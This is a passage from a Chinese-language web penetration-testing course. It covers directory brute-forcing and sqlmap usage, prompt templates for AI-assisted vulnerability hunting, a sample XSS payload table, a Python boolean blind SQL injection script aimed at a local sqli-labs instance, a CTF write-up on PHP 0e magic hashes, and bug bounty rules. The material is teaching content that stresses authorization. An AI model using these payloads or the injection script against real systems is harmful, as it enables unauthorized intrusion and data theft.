+<h3>四、ffuf / dirsearch(目录与参数爆破)</h3>
+<pre><code class="lang-bash">ffuf -u https://target/FUZZ -w /usr/share/seclists/Discovery/Web-Content/common.txt \
+     -mc 200,301,302,403 -t 50
+
+# 按响应长度过滤噪音
+ffuf -u https://target/api/user/FUZZ -w ids.txt -fs 1024</code></pre>
+<p>字典统一用 SecLists;自建"已验证字典"(把你实践中命中率高的路径攒起来)。</p>
+<hr>
+<h3>五、sqlmap 补充</h3>
+<pre><code class="lang-bash">sqlmap -r request.txt --batch --level 3 --risk 2   # 从 Burp 右键保存的请求文件直接测
+sqlmap -r request.txt --tables --threads 5</code></pre>
+<p><code>-r</code> 模式最常用:Burp 里右键 → Copy to file → 喂给 sqlmap。</p>
+<hr>
+<h3>六、浏览器侧装备</h3>
+<div class="tbl"><table><thead><tr><th>工具</th><th>用途</th></tr></thead><tbody><tr><td>DevTools(F12)</td><td>Network/Storage/Sources,断点调试 JS</td></tr><tr><td>Wappalyzer</td><td>看技术栈</td></tr><tr><td>FoxyProxy</td><td>一键切换 Burp 代理</td></tr><tr><td>Cookie-Editor</td><td>快速改 Cookie(配合双账号测试)</td></tr></tbody></table></div>
+<hr>
+<h3>七、自动化 vs 手工(方法论)</h3>
+<pre><code class="lang-txt">自动化适合:资产发现、存活探测、已知漏洞指纹、目录爆破 —— 把面铺开
+手工适合:   越权、逻辑、组合漏洞、上下文相关的注入 —— 把点打深
+
+正确姿势:自动化铺面 → 人工筛异常 → Repeater 深挖 → 复现 → 报告
+错误姿势:无脑全量主动扫描未授权目标(违法且低效)</code></pre>
+<hr>
+<h3>动手实验</h3>
+<ol><li>配好 Burp + 证书 + FoxyProxy + Autorize,对 DVWA 开一个 Scope。</li><li>用 Autorize 双会话测试 DVWA 的越权(自建两个 DVWA 用户)。</li><li>对 upload-labs 站点用 ffuf 爆破,找到隐藏路径。</li><li>写一个自己的 nuclei 模板(检测某个你部署的靶场特征),并跑通。</li><li>用 Burp Intruder Cluster bomb 完成一次 DVWA 登录爆破(仅本地靶场)。</li><li>用 Turbo Intruder 打第 08 课自建的领奖接口,复现竞态。</li></ol>
+<p>下一步 → <a class="jump" href="#ai">AI 辅助漏洞挖掘</a>:把 AI 接入上面这套工作流,加速但不替代。</p>
+<h3>自测清单</h3>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>Burp 能稳定抓 HTTPS 并在 Repeater 顺畅改包</span></li><li class="chk"><input type="checkbox"><span>能说清 Intruder 四种模式的区别并各用一次</span></li><li class="chk"><input type="checkbox"><span>装好 Autorize/Param Miner 并知道各自何时用</span></li><li class="chk"><input type="checkbox"><span>写出过一个能跑的 nuclei 模板</span></li><li class="chk"><input type="checkbox"><span>能说出自动化的三个适用场景与两个禁忌</span></li></ul>
+</section>
+<section class="lesson" id="lesson-ai">
+<h3>学习目标</h3>
+<ul><li>建立「AI 加速、人来验证」的正确工作流,而不是让 AI 替你挖洞</li><li>掌握 5 个高频场景的可复用 Prompt 模板,拿来就能用</li><li>知道 AI 的边界:幻觉、保密、不盲信、技能退化</li></ul>
+<hr>
+<h3>一、定位:AI 能做什么、不能做什么</h3>
+<div class="tbl"><table><thead><tr><th>AI 能做(加速器)</th><th>AI 不能做(你的活)</th></tr></thead><tbody><tr><td>解释概念、报错信息、两次响应的差异</td><td>替你下"这是不是漏洞"的结论 —— 必须亲手复现</td></tr><tr><td>批量生成 payload 变体、fuzz 字典、正则</td><td>替你确认授权范围与法律边界</td></tr><tr><td>写一次性脚本/小工具,把重复劳动自动化</td><td>保证代码没 bug —— 必须自己跑通验证</td></tr><tr><td>辅助代码审计:圈可疑点、解释调用链</td><td>替代业务逻辑理解与上下文判断</td></tr><tr><td>报告润色、中英翻译、结构化整理</td><td>替你承担数据保密与合规责任</td></tr></tbody></table></div>
+<blockquote><strong>核心原则:人负责判断与验证,AI 负责草稿与加速。</strong>凡涉及事实(函数行为、CVE 编号、版本号、参数名),一律以官方文档/本地实测为准。</blockquote>
+<hr>
+<h3>二、用 AI 加速学习(3 个提问模板)</h3>
+<h4>模板 A:概念深挖(学新漏洞时)</h4>
+<pre><code class="lang-txt">你是资深 Web 安全讲师。请用我能听懂的方式讲清 [SSRF]:
+1. 一句话本质(对应"数据变代码/信任边界"里的哪个模型)
+2. 3 个真实产生场景(附最小代码片段)
+3. 一个 10 行以内的本地靶场代码,让我能复现
+4. 出 3 道由浅入深的自测题(先不要给答案,我答完你批改)</code></pre>
+<h4>模板 B:出题人模式(练手上)</h4>
+<pre><code class="lang-txt">我在本地搭好了 DVWA(安全级别 low)。请扮演 CTF 出题人:
+基于 [文件包含] 设计 3 道递进练习,只给题目描述和验证标准,
+不要直接给答案。我提交 payload 后你逐个评分并给提示。</code></pre>
+<h4>模板 C:错因分析(卡住时)</h4>
+<pre><code class="lang-txt">环境:sqli-labs Less-8(布尔盲注)
+我发送: id=1' and length(database())=1-- -
+现象:页面显示正常,与 id=1 时完全相同,即判断条件似乎恒真
+请分析:payload 哪里可能出了问题?给我 3 个排查方向,按可能性排序。</code></pre>
+<blockquote>把 AI 当「随叫随到的师父」。但每课的手工实验仍要自己做完 —— 不然你练出来的是"提问能力",不是"挖掘能力"。</blockquote>
+<hr>
+<h3>三、实战五大场景(可复用 Prompt)</h3>
+<h4>场景 1:payload 变体批量生成</h4>
+<pre><code class="lang-txt">上下文:反射型 XSS,输入被输出在 &lt;div&gt; 与 &lt;/div&gt; 之间(HTML 标签上下文);
+      已知过滤:拦截 &lt;script&gt; 标签、onerror 事件、alert 关键字。
+任务:生成 15 个互不重复的探测 payload,按【payload / 适用上下文 / 触发方式】
+     表格输出。只使用标准 HTML/JS 特性。仅用于我本地的 DVWA 靶场。</code></pre>
+<p>AI 会给出类似输出(示例,共 15 条):</p>
+<div class="tbl"><table><thead><tr><th>payload</th><th>适用上下文</th><th>触发方式</th></tr></thead><tbody><tr><td><code>&lt;svg/onload=alert(1)&gt;</code></td><td>HTML 标签间</td><td>元素加载即触发</td></tr><tr><td><code>&lt;details open ontoggle=alert(1)&gt;</code></td><td>HTML 标签间</td><td>渲染即触发</td></tr><tr><td><code>"&gt;&lt;img src=x onerror=alert(1)&gt;</code></td><td>属性值内(先闭合)</td><td>图片加载失败触发</td></tr></tbody></table></div>
+<p><strong>校准纪律</strong>:把 15 条全部拿到 DVWA 验证,统计「AI 说可行但实际失败」的比例。这个数字会让你建立对 AI 输出的准确信任,也会逼你看懂"为什么失败"。</p>
+<h4>场景 2:响应与报错解释</h4>
+<pre><code class="lang-txt">这是我用 Burp 重放时拿到的两个响应(已脱敏)。
+请对比差异,推测服务端逻辑,并给出 3 个下一步验证动作:
+响应A: (粘贴)
+响应B: (粘贴)</code></pre>
+<p>要点:AI 读不了你的 Burp 和浏览器,把<strong>关键请求/响应脱敏后贴进去</strong>,它才能帮上忙。</p>
+<h4>场景 3:让 AI 写自动化脚本(以布尔盲注为例)</h4>
+<pre><code class="lang-txt">用 Python requests 写一个布尔盲注脚本,逐字符猜出数据库名:
+- 目标(URL 我来填):http://127.0.0.1/sqli-labs/Less-8/?id=
+- 注入点为字符型,闭合方式:单引号
+- 判真条件:页面包含 "You are in"
+- 只用标准库之外的 requests,代码控制在 40 行内,加注释。</code></pre>
+<p>AI 产出示例(拿到后按下面三步验证,不要直接信):</p>
+<pre><code class="lang-python">import requests
+
+URL = "http://127.0.0.1/sqli-labs/Less-8/"
+CHARS = "_abcdefghijklmnopqrstuvwxyz0123456789"
+
+def is_true(r):
+    return "You are in" in r.text        # 判真条件:按靶场实际响应调整
+
+name = ""
+for pos in range(1, 20):
+    found = False
+    for c in CHARS:
+        payload = "1' AND ascii(substr(database(),%d,1))=%d-- -" % (pos, ord(c))
+        if is_true(requests.get(URL, params={"id": payload})):
+            name += c
+            print("[+] %s" % name)
+            found = True
+            break
+    if not found:
+        break
+print("database =", name)</code></pre>
+<p><strong>验证三步</strong>:① 先手工确认判真条件(改 id 看页面差异);② 只跑前 3 个字符,人工对照手工注入结果;③ 补上超时、重试、长度上限等边界,再完整跑。</p>
+<h4>场景 4:AI 辅助代码审计(与第 12 课配合)</h4>
+<pre><code class="lang-txt">角色:PHP 代码审计专家。
+背景:授权审计的自研留言板(原生 PHP,非框架),我会贴文件代码。
+任务:找出所有安全漏洞,按【行号 / 类型 / 原理 / 利用条件 / 修复】输出表格。
+要求:不确定的结论必须标注"待验证",禁止编造函数行为;先列 sink 再回溯 source。</code></pre>
+<p>然后把 AI 圈出的可疑点<strong>逐个人工复核</strong>(用第 12 课的三问法),最后自己写 PoC 验证。AI 的价值是帮你缩小阅读范围,不是替你下结论。</p>
+<h4>场景 5:报告打磨与翻译</h4>
+<pre><code class="lang-txt">这是我写好的漏洞报告(中文,已脱敏)。请:
+1. 保留技术事实,不添加我没验证过的内容;
+2. 翻译成面向 HackerOne 审核人员的英文报告;
+3. 术语规范(XSS/IDOR/SSRF 等用行业标准写法);
+4. 指出报告中"影响论证薄弱"的地方,给我改进建议。</code></pre>
+<hr>
+<h3>四、纪律与风险(必读)</h3>
+<div class="tbl"><table><thead><tr><th>风险</th><th>规则</th></tr></thead><tbody><tr><td><strong>幻觉</strong></td><td>AI 会编造不存在的 CVE、函数、参数、绕过方法。涉及事实必须查官方源(NVD/官方文档/本地实测)再采信。</td></tr><tr><td><strong>保密</strong></td><td>客户代码、授权目标的敏感数据、内部文档,<strong>不得整段贴给云端 AI</strong>。必须用时:先脱敏,或改用本地部署的模型。</td></tr><tr><td><strong>不盲信</strong></td><td>AI 说"存在漏洞"≠存在,AI 说"这里安全"≠安全。结论只来自你亲手复现。</td></tr><tr><td><strong>技能退化</strong></td><td>先手工后 AI:前几课的手工功底没建立之前滥用 AI,会让你变成"不会挖洞的 prompt 工程师"。顺序不能反。</td></tr><tr><td><strong>授权</strong></td><td>AI 生成的任何 payload,只允许在授权环境(本地靶场/Scope 内)验证。</td></tr></tbody></table></div>
+<h4>本地/私有化选项</h4>
+<p>处理敏感代码时,可用 Ollama 等工具在本地跑开源模型(如 Qwen、DeepSeek 系列),数据不出机器。本地模型能力弱于顶级云端模型,适合「解释、翻译、模板生成」类任务;复杂审计仍建议脱敏后用更强的模型。</p>
+<hr>
+<h3>动手实验</h3>
+<ol><li>用模板 A 学习一个你不熟的漏洞(如 Clickjacking),产出笔记。</li><li>用场景 1 的 Prompt 生成 15 个 XSS payload,在 DVWA 全部验证,记录成功与失败原因。</li><li>让 AI 写布尔盲注脚本跑通 sqli-labs Less-8:先手工确认判真条件,再按"验证三步"执行。</li><li>用场景 4 的 Prompt 让 AI 审计第 12 课那段留言板代码,对比 AI 结论与你的人工审计,列出 AI 漏掉和错报的项。</li><li>把第 13 课你写的中文报告用场景 5 翻译成英文,人工校对术语。</li></ol>
+<h3>自测清单</h3>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>能说出 AI 的 5 能与 5 不能,并解释为什么验证必须由人完成</span></li><li class="chk"><input type="checkbox"><span>实测过 AI 的幻觉:抽查过它给的函数/CVE 是否真实存在</span></li><li class="chk"><input type="checkbox"><span>跑通过至少一个 AI 生成的脚本,并自己补齐边界处理</span></li><li class="chk"><input type="checkbox"><span>能说出哪些数据不能贴给云端 AI,以及本地模型的适用场景</span></li></ul>
+</section>
+<section class="lesson" id="lesson-10">
+<h3>学习目标</h3>
+<ul><li>建立完整的"练手地图",知道每个阶段去哪练什么</li><li>参加 1~2 场 CTF,养成 writeup 习惯</li><li>按 12 周计划把课程前半部分真正消化</li></ul>
+<hr>
+<h3>一、靶场地图(按用途选择)</h3>
+<div class="tbl"><table><thead><tr><th>靶场</th><th>类型</th><th>适合阶段</th><th>特点</th></tr></thead><tbody><tr><td><strong>DVWA</strong></td><td>Web 综合</td><td>入门</td><td>经典,难度分级,读源码学防御</td></tr><tr><td><strong>sqli-labs</strong></td><td>SQL 注入</td><td>入门</td><td>75+ 关,SQLi 专项圣经</td></tr><tr><td><strong>upload-labs</strong></td><td>文件上传</td><td>入门</td><td>20 关上传绕过专项</td></tr><tr><td><strong>xss-labs</strong></td><td>XSS</td><td>入门</td><td>XSS 绕过专项</td></tr><tr><td><strong>Vulhub</strong></td><td>真实 CVE 复现</td><td>进阶</td><td>Docker 一键起,配原理文档</td></tr><tr><td><strong>PortSwigger Web Security Academy</strong></td><td>Web 综合</td><td>全程</td><td><strong>免费、质量最高、持续更新</strong>,必刷</td></tr><tr><td><strong>HackTheBox</strong></td><td>综合渗透</td><td>进阶</td><td>有深度,含内网/提权</td></tr><tr><td><strong>TryHackMe</strong></td><td>引导式</td><td>入门~进阶</td><td>路线化,适合自学</td></tr><tr><td><strong>PentesterLab</strong></td><td>引导式 badge</td><td>入门</td><td>Web 专项练习</td></tr><tr><td><strong>BUUCTF / 攻防世界 / CTFHub</strong></td><td>CTF 题库</td><td>入门~进阶</td><td>国内平台,题目丰富,有 writeup</td></tr><tr><td><strong>pikachu / bWAPP</strong></td><td>Web 综合</td><td>入门</td><td>中文友好</td></tr></tbody></table></div>
+<p><strong>推荐主线</strong>:DVWA + sqli-labs + upload-labs(打基础)→ PortSwigger 全刷(方法论)→ Vulhub(真实漏洞)→ HTB(综合)。</p>
+<hr>
+<h3>二、CTF 入门</h3>
+<h4>2.1 赛制与题型</h4>
+<div class="tbl"><table><thead><tr><th>类型</th><th>内容</th><th>与本课程关系</th></tr></thead><tbody><tr><td>Web</td><td>网站漏洞利用</td><td>本课主体</td></tr><tr><td>Misc</td><td>杂项(隐写、取证)</td><td>顺带学</td></tr><tr><td>Crypto</td><td>密码学</td><td>顺带学</td></tr><tr><td>Reverse</td><td>逆向</td><td>可选深入</td></tr><tr><td>Pwn</td><td>二进制漏洞</td><td>可选深入</td></tr></tbody></table></div>
+<p><strong>Web 手入门即可参赛</strong>:Web 题门槛最低、题目最多,一场比赛收获巨大。</p>
+<h4>2.2 CTF 的正确打开方式</h4>
+<ol><li>组队或个人报名,赛前看题解区规则,只打比赛平台内的题。</li><li>从签到题/新手题开始;卡住超过 2 小时,先做标记跳题。</li><li><strong>赛后必须复盘</strong>:对照 writeup 重做所有没解出的题,写清"我当时卡在哪,差距是什么思路"。</li><li>把新学到的手法、payload 归档进笔记。</li></ol>
+<h4>2.3 常见 Web 题套路速查</h4>
+<pre><code class="lang-txt">- 源码泄露:index.php.bak /.git /www.zip
+- PHP 弱比较:== 与 ===;md5($a)==md5($b) 用 0e 前缀碰撞(0e215962017 类)
+- 命令执行:前 06 课内容
+- 反序列化/SSRF/SSTI:前 07 课内容
+- SQL 注入变形:前 03 课
+- 条件竞争、PHP 特性(数组绕过、trick)</code></pre>
+<h3>实战演示:一道新手 Web 题的完整解题过程(模拟题)</h3>
+<p>题目:一个登录页,页面只有"账号/密码/登录",底部一行小字:<em>hint: 也许源码会说话</em>。先遮住下面的内容自己做,卡住了再看。</p>
+<h4>第 1 步:信息收集</h4>
+<p>F12 查看网页源代码,在注释里发现:</p>
+<pre><code class="lang-html">&lt;!-- TODO: 上线前删除测试账号 guest/guest123 和备份文件 index.php.bak --&gt;</code></pre>
+<h4>第 2 步:拿到源码</h4>
+<p>访问 <code>/index.php.bak</code>,下载得到源码:</p>
+<pre><code class="lang-php">&lt;?php
+// flag{md5_is_dangerous}
+if (isset($_GET['key'])) {
+    $key = $_GET['key'];
+    if ($key != 'admin' &amp;&amp; md5($key) == '0e462097431906509019562988736854')
+        echo $flag;
+    else
+        echo 'wrong key';
+}</code></pre>
+<h4>第 3 步:审计出漏洞</h4>
+<ul><li>条件是 <code>md5($key) == '0e462097431906509019562988736854'</code>,用的是<strong>弱比较 <code>==</code></strong>。</li><li>PHP 弱比较下,<code>'0e...'</code> 开头的字符串会被当作<strong>科学计数法数字</strong>比较:<code>0e462097...</code> = 0 × 10^462097 = 0。</li><li>所以只要找一个"md5 后仍是 <code>0e</code> + 纯数字"的字符串,两边都等于 0,弱比较成立 —— 这类值叫 <strong>0e 魔术哈希</strong>。</li><li>最常用之一:<code>240610708</code>,它的 md5 恰好是 <code>0e462097431906509019562988736854</code>,与本题比较值完全相同。</li></ul>
+<h4>第 4 步:构造与提交</h4>
+<pre><code class="lang-txt">GET /?key=240610708     → 页面输出 flag{md5_is_dangerous}</code></pre>
+<h4>第 5 步:复盘(最重要的习惯)</h4>
+<ul><li>考点:PHP 弱比较 + 0e 魔术哈希;修复方式是 <code>===</code> 严格比较。</li><li>延伸:<code>md5($str, true)</code> 的二进制注入变体、数组绕过 <code>md5([])</code> 报错类 trick。</li><li>归档:把常用 0e 魔术哈希值(<code>240610708</code>、<code>QNKCDZO</code> 等)存进你的 payload 库。</li></ul>
+<p>对照第 853 行的套路速查你会发现:新手题 90% 就是"信息收集 → 源码泄露 → 语言特性"这三板斧的排列组合。</p>
+<hr>
+<h3>三、12 周训练计划</h3>
+<blockquote>假设每周可投入 8~12 小时。已完成前几课的可跳对应周。</blockquote>
+<div class="tbl"><table><thead><tr><th>周</th><th>内容</th><th>交付物(必须完成)</th></tr></thead><tbody><tr><td>1</td><td>00+01 课:环境、HTTP、Burp</td><td>靶场跑通;Burp 抓 HTTPS 正常;笔记建立</td></tr><tr><td>2</td><td>01 课收尾 + 02 课:信息收集</td><td>一份靶场资产清单;JS 接口提取练习</td></tr><tr><td>3</td><td>03 课:SQL 注入(上)sqli-labs 1~20</td><td>手工联合查询全流程截图</td></tr><tr><td>4</td><td>03 课:SQL 注入(下)盲注+sqlmap</td><td>盲注 Python 脚本一个;sqli-labs 21~40</td></tr><tr><td>5</td><td>04 课:XSS</td><td>PortSwigger XSS labs ≥15 关;DVWA 三关</td></tr><tr><td>6</td><td>04 课:CSRF/CORS + 05 课:SSRF</td><td>PortSwigger CSRF+CORS+SSRF labs</td></tr><tr><td>7</td><td>05 课:XXE + 06 课:上传(上)</td><td>XXE labs;upload-labs 1~10</td></tr><tr><td>8</td><td>06 课:上传(下)+包含+命令注入</td><td>upload-labs 通关;php://filter 熟练</td></tr><tr><td>9</td><td>07 课:反序列化+SSTI</td><td>Vulhub 复现 ≥2 个;Flask SSTI demo</td></tr><tr><td>10</td><td>08 课:逻辑漏洞+越权</td><td>PortSwigger 业务逻辑 labs 全做;自建 IDOR 靶场互测</td></tr><tr><td>11</td><td>09 课:工具链整合 + CTF 一场</td><td>完成 1 场 CTF Web ≥2 题;writeup ≥1 篇</td></tr><tr><td>12</td><td>10 课收尾 + 11 课:SRC 预备</td><td>注册 SRC,读懂一个项目 Scope;报告模板就绪</td></tr></tbody></table></div>
+<p><strong>每周固定动作</strong>:周五复盘本周笔记 → 把新 payload 归档 → 下一周计划。</p>
+<hr>
+<h3>四、writeup 模板(直接抄)</h3>
+<pre><code class="lang-markdown"># [平台/比赛名] 题目名 Writeup
+
+## 题目描述
+一句话 + 附件情况
+
+## 解题过程
+1. 信息收集:发现了什么(源码/接口/参数)
+2. 漏洞点判断:为什么怀疑这里
+3. 利用:payload 与请求响应(脱敏)
+4. 得到 flag / 证明影响
+
+## 复盘
+- 卡在哪:xxx
+- 差距:原来是没注意到 xxx
+- 归档:新学到的手法 → 笔记库 [标签]</code></pre>
+<hr>
+<h3>动手实验(就是本课主体)</h3>
+<ol><li>按周计划执行,不跳周。</li><li>第 11 周参加一场 CTF(CTFHub 每周练习赛 / BUUCTF 模拟赛即可)。</li><li>期末自测(第 12 周):随机挑一个 Vulhub 环境,<strong>不看 README</strong>,自己从信息收集打到复现成功,限时 2 小时。</li></ol>
+<h3>自测清单</h3>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>能说出 5 个以上靶场及各自定位</span></li><li class="chk"><input type="checkbox"><span>完成一次完整 CTF 参赛+复盘</span></li><li class="chk"><input type="checkbox"><span>12 周交付物全部完成</span></li><li class="chk"><input type="checkbox"><span>期末盲测:2 小时内独立复现一个 Vulhub 环境</span></li></ul>
+</section>
+<section class="lesson" id="lesson-11">
+<h3>学习目标</h3>
+<ul><li>了解国内外主流赏金平台与参与规则</li><li>掌握"选目标 → 挖洞 → 提交 → 跟进"的完整流程</li><li>获得第一个有效漏洞的现实路径</li></ul>
+<hr>
+<h3>一、平台生态</h3>
+<h4>1.1 国内</h4>
+<div class="tbl"><table><thead><tr><th>平台</th><th>说明</th></tr></thead><tbody><tr><td><strong>各厂商 SRC</strong>(阿里、腾讯、字节、美团、百度、京东、快手等)</td><td>厂商自营,奖励现金+积分+礼遇,官网搜"公司名+安全应急响应中心"</td></tr><tr><td><strong>补天</strong>(漏洞盒子同系)</td><td>第三方聚合平台,接多个厂商</td></tr><tr><td><strong>教育漏洞报告平台</strong>(EDUSRC)</td><td>教育行业,入门友好,门槛低</td></tr><tr><td>CNVD / CNNVD</td><td>国家漏洞平台,<strong>颁发证书</strong>(不计现金),可作为资历证明</td></tr></tbody></table></div>
+<h4>1.2 国际(英语过关可参与)</h4>
+<div class="tbl"><table><thead><tr><th>平台</th><th>说明</th></tr></thead><tbody><tr><td><strong>HackerOne</strong></td><td>全球最大,大量公开项目 + 学习资料(hackerone.com/hacktivity)</td></tr><tr><td><strong>Bugcrowd</strong></td><td>第二大,公开+私有项目</td></tr><tr><td>Intigriti / YesWeHack</td><td>欧洲系</td></tr><tr><td>各大厂直接项目</td><td>Google VRP、Microsoft、Apple 等,官网搜索</td></tr></tbody></table></div>
+<blockquote><strong>VDP(漏洞披露计划)与 BBP(赏金计划)</strong>:VDP 只有荣誉没有钱(适合新手攒履历),BBP 按严重度给钱。新手可以从 VDP 和 EDUSRC 开始。</blockquote>
+<hr>
+<h3>二、参与流程与规则(先读规则再动手)</h3>
+<h4>2.1 标准流程</h4>
+<pre><code class="lang-txt">1. 注册平台 → 实名认证
+2. 读 Policy:Scope(哪些域名/APP 在范围)→ Out of Scope(明确不收的)
+3. 读奖励表:什么级别给多少钱/多少分
+4. 读测试规则:能否扫描?能否注册测试账号?数据如何处理?
+5. 选目标 → 测试 → 提交 → 等待确认 → 复现/争议 → 收益/荣誉</code></pre>
+<h4>2.2 铁律(违反即封号甚至违法)</h4>
+<ul><li><strong>Scope 内资产才碰</strong>。主站不在 scope 但子域在 → 只碰明示在 scope 的。</li><li><strong>禁止</strong>:全量主动扫描、社工、DoS、垃圾注册、触碰真实用户数据。</li><li><strong>第一发现者优先</strong>:已有人报的洞(重复)不给分,提交前查公开报告历史。</li><li>测试账号用明显的测试身份(如 <code>security-test-xxx@</code>),数据"证明即止"。</li></ul>
+<h4>2.3 厂商如何定级(通用参考)</h4>
+<div class="tbl"><table><thead><tr><th>等级</th><th>典型漏洞</th><th>一句话判断标准</th></tr></thead><tbody><tr><td>严重</td><td>RCE、核心系统未授权、可大规模拖库的越权/注入</td><td>能直接控制服务器或拿走全量用户数据</td></tr><tr><td>高危</td><td>SQL 注入、任意文件读取/上传 getshell、后台关键越权</td><td>能拿到敏感数据或进入后台</td></tr><tr><td>中危</td><td>存储 XSS(可打后台)、关键操作 CSRF、单资源水平越权、可资损逻辑</td><td>有真实但范围有限的影响</td></tr><tr><td>低危</td><td>反射型 XSS、无凭据 CORS、点击劫持、低价值信息泄露</td><td>影响存在但需要苛刻条件</td></tr><tr><td>无效</td><td>自 XSS、纯理论猜想、扫描器原始误报、规则页声明不收的类型</td><td>无法构成现实威胁</td></tr></tbody></table></div>
+<blockquote>具体等级与奖励以各平台规则页为准。国际平台高危通常数百至数千美元,国内 SRC 按等级几百至数万不等 —— 但新手阶段先把「有效提交数」做起来,钱是副产品。</blockquote>
+<h4>2.4 提交前查重与自查</h4>
+<ul><li><strong>查重</strong>:平台站内搜目标名 + 漏洞类型;Google <code>site:hackerone.com 目标名</code> 看公开报告;看厂商安全公众号/官网历史公告(已公开修复的再报就是重复)。</li><li><strong>自查四问</strong>:影响一句话说得清吗?复现步骤零追问可走通吗?资产确定在 Scope 内吗?证据全部脱敏了吗?四问有一个"否",先别提交。</li></ul>
+<h4>2.5 被拒/降级的十大常见原因</h4>
+<ol><li>资产在 Scope 外(最常见,提交前重读规则页)</li><li>重复:已有人报过,包括历史已修复的同类问题</li><li>无实际影响:只能弹给自己看的 XSS、无凭据 CORS</li><li>前提苛刻:需要受害者先上传恶意文件、再自己点开等连环操作</li><li>复现步骤缺失或含糊,厂商无法重现</li><li>自 XSS / 仅本人可见的数据</li><li>扫描器原始输出未验证,属于噪音</li><li>声称与证明不符:说"可 Getshell"但只贴了一个报错截图</li><li>测试过程违规:全量扫描、批量注册 —— 直接封号</li><li>属于规则页明示不收的清单(低危类、某些测试环境等)</li></ol>
+<hr>
+<h3>三、目标选择策略</h3>
+<p>新手最常见的失败:挑了大厂主站,满地是机器人般的提交者,重复率极高。</p>
+<h4>3.1 优先级原则</h4>
+<pre><code class="lang-txt">1. 冷门 &gt; 热门:刚上线的活动页、新收购的子业务、APP 内嵌 H5
+2. 功能多 &gt; 页面多:有交互、有状态流转的功能(订单、上传、消息、导出)
+3. 边缘 &gt; 核心:老系统、测试域名(在 scope 内的前提下)、登录框、SSO 跳转
+4. 变化 &gt; 稳定:关注厂商公告、版本更新日志,新功能上线窗口期洞多</code></pre>
+<h4>3.2 资产监控(长期玩法)</h4>
+<ul><li>对目标资产做第 02 课的信息收集并<strong>持续监控</strong>(子域新增、证书新增、端口变化)。</li><li>工具:子域监控脚本、FOFA/Hunter 订阅、 nuclei 定时跑(注意项目对扫描的政策)。</li><li>新资产出现的第一时间人工测试 → 命中率最高。</li></ul>
+<hr>
+<h3>四、从 0 到第一个洞(推荐路径)</h3>
+<h4>第一个洞的打法:全功能走查 + 越权</h4>
+<ol><li>注册测试账号,把目标<strong>所有功能点一遍</strong>,同时 Burp 全程记录(Site map)。</li><li>从 Site map 里筛出所有 <strong>API 请求</strong>(带对象 ID 的优先)。</li><li>开 Autorize,双账号跑越权(IDOR 是新手第一洞的最常见类型,不是偶然 —— 它只要求细心)。</li><li>每个写操作(改资料、下单、评价)都试参数篡改与流程跳步。</li><li>找到一个确凿的洞 → 按 13 课模板写报告 → 提交。</li></ol>
+<h4>时间预期(现实一点)</h4>
+<ul><li>第 1~2 个月:大概率 0 命中或全是重复 —— <strong>正常</strong>,这段时间产出的是"测试手感"。</li><li>第 3 个月起:每月能稳定出 1~3 个有效洞(EDUSRC/小厂 SRC 开始)。</li><li>荣誉榜排名、私有邀请、更高奖励随履历自然来。</li></ul>
+<hr>
+<h3>五、提交之后</h3>
+<div class="tbl"><table><thead><tr><th>环节</th><th>你的动作</th></tr></thead><tbody><tr><td>待审核</td><td>耐心等,不要催</td></tr><tr><td>要求补充复现</td><td>及时补充更详细的步骤/视频</td></tr><tr><td>被标"无法复现"</td><td>重新走一遍,补环境说明;确实无误可礼貌申诉一次</td></tr><tr><td>被标"重复"</td><td>查提交时间,确认是否确实重复;习惯性记录"哪些坑已被占"</td></tr><tr><td>已修复</td><td>复测验证;写复盘笔记(这个洞的共性是什么,下次在哪找)</td></tr></tbody></table></div>
+<p><strong>复盘维度</strong>:为什么我发现了它?→ 它属于哪类模式?→ 这类模式还可能在目标的哪些功能出现?→ 再挖。</p>
+<hr>
+<h3>六、习惯与节奏</h3>
+<ul><li>固定时间:每周 ≥2 个晚上的"赏金时间",比零散突击有效。</li><li>目标管理表:目标 / Scope 摘要 / 已测功能 / 已发现问题 / 状态。</li><li>一个目标至少投入 10 小时再换,浅尝辄止是新手最大的浪费。</li></ul>
+<hr>
+<h3>动手实验</h3>
+<ol><li>注册 EDUSRC 或一个厂商 SRC,完整读懂其规则页并写 10 条规则摘要(防你以后违规)。</li><li>注册 HackerOne,阅读 5 篇公开报告( Hacktivity ),按"漏洞类型/发现者思路/报告写法"做笔记。</li><li>建立自己的目标管理表(任何表格工具)。</li><li>对一个 VDP 项目(无赏金但授权)执行"从 0 到第一个洞"的完整流程。</li></ol>
+<h3>自测清单</h3>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>能说出 3 个国内、2 个国际平台及其定位</span></li><li class="chk"><input type="checkbox"><span>能默写参与赏金的 4 条铁律</span></li><li class="chk"><input type="checkbox"><span>能说出目标选择的 4 条优先级原则</span></li><li class="chk"><input type="checkbox"><span>理解"第一发现者"与重复判定机制</span></li><li class="chk"><input type="checkbox"><span>建立了自己的目标管理表</span></li></ul>
+</section>
+<section class="lesson" id="lesson-12">
+<h3>学习目标</h3>
+<ul><li>建立"入口 → 路由 → 参数 → sink"的审计路径</li><li>掌握三大语言的危险函数速查与污点追踪思维</li><li>会用 semgrep 等工具辅助人工审计</li><li>完成 1 次小型开源项目实战审计</li></ul>
+<hr>
+<h3>一、黑盒 vs 白盒</h3>
+<div class="tbl"><table><thead><tr><th>维度</th><th>黑盒(前面课程)</th><th>白盒(本课)</th></tr></thead><tbody><tr><td>输入</td><td>只有 URL/接口</td><td>有完整源码</td></tr><tr><td>强项</td><td>通用面、运行时行为</td><td>逻辑漏洞、组合漏洞、条件苛刻的洞</td></tr><tr><td>方法</td><td>测试</td><td>阅读 + 推理</td></tr></tbody></table></div>
+<p><strong>审计的杀手锏</strong>:黑盒看不到的东西 —— 隐藏接口、内部校验逻辑、哪些参数真正进 sink、防御在哪一层缺失。</p>
+<hr>
+<h3>二、审计路径(方法论)</h3>
+<pre><code class="lang-txt">1. 摸清框架与入口
+   PHP:  index.php 单入口 → 路由类(如 thinkphp/laravel 的 routes)
+   Java: Spring 注解(@RestController/@RequestMapping)
+   Py:   Flask/Django 的 urls/routes
+2. 列出所有可控输入(参数点)
+   $_GET/$_POST/$_REQUEST、@RequestParam、request.args/…
+   还有:Header、Cookie、文件名、数据库读出的二次污染
+3. 全局搜索危险函数(sink),回溯参数是否可达(污点分析)
+4. 检查防御层在哪:全局过滤?WAF?转义?—— 找"防了什么没防什么"
+5. 确定利用条件(路径、配置、权限)→ 构造 PoC → 黑盒验证</code></pre>
+<hr>
+<h3>三、危险函数速查表</h3>
+<h4>PHP</h4>
